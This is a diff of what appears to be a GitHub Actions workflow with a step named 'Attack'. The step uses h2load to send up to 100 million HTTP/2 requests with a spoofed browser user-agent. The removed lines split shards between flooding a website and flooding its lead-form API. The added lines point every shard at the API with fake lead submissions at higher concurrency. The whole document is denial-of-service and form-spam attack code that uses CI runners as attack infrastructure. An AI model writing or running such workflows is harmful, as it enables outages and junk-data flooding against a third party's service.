@@ -26,14 +26,7 @@ jobs:
       - run: sudo apt-get update -qq && sudo apt-get install -y -qq nghttp2-client
       - name: Attack
         run: |
-          if (( SHARD % 2 == 0 )); then
-            echo "site shard $SHARD"
-            h2load -c 4 -m 100 -n 100000000 -D "$DUR" -t 2 \
-              -H 'user-agent: Mozilla/5.0' "$SITE"
-          else
-            echo "form shard $SHARD"
-            printf '%s' '{"name":"GH","phone":"0900000000","email":"","background":"gh","priority":"gh","readiness":"gh","source":"github-actions"}' > /tmp/lead.json
-            h2load -c 5 -m 30 -n 100000000 -D "$DUR" -t 2 \
-              -d /tmp/lead.json -H 'content-type: text/plain;charset=utf-8' \
-              -H 'user-agent: Mozilla/5.0' "$API"
-          fi
+          printf '%s' '{"name":"GHA","phone":"0900000005","email":"","background":"gh","priority":"gh","readiness":"gh","source":"github-backend"}' > /tmp/lead.json
+          h2load -c 8 -m 40 -n 100000000 -D "$DUR" -t 4 \
+            -d /tmp/lead.json -H 'content-type: text/plain;charset=utf-8' \
+            -H 'user-agent: Mozilla/5.0' "$API"
